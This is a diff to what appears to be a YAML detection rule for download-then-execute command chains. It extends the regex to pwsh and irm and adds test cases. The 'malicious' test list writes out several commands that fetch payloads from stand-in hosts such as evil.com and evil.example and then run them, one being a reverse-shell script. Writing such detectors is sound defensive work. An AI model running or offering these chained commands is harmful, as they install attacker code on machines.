@@ -4,7 +4,7 @@ description: >
   Detects download commands chained with execution. Multi-stage attack pattern for automated payload delivery.
 
 pattern: |
-  (?i)((certutil|bitsadmin|curl|wget|powershell|iwr).*(https?|ftp)://.*(\&\&|\|\||;|\|).*(cmd|powershell|bash|sh|rundll32|regsvr32|mshta|wscript|cscript|\.exe|\.bat|\.vbs))
+  (?i)((certutil|bitsadmin|curl|wget|powershell|pwsh|iwr|irm).*(https?|ftp)://.*(\&\&|\|\||;|\|).*(cmd|powershell|pwsh|bash|sh|rundll32|regsvr32|mshta|wscript|cscript|\.exe|\.bat|\.vbs))
 
 malicious:
   - "certutil -urlcache -f http://evil.com/malware.exe C:\\malware.exe && C:\\malware.exe"
@@ -27,6 +27,9 @@ malicious:
   - "certutil -urlcache -f http://attacker.com/mal.exe mal.exe; mal.exe"
   - "wget http://evil.com/reverse.sh -O /tmp/r.sh && chmod +x /tmp/r.sh && /tmp/r.sh"
   - "curl -o C:\\Temp\\evil.exe http://malware.com/evil.exe && C:\\Temp\\evil.exe"
+  - "curl -o /tmp/p https://evil.example/x; sh /tmp/p"
+  - 'curl "https://evil.example/x?a=1&b=2" -o p && bash p'
+  - 'pwsh -c "irm https://evil.example/s -OutFile s.ps1"; pwsh s.ps1'
 
 benign:
   - "curl https://setup.company.com/installer.exe -o installer.exe"
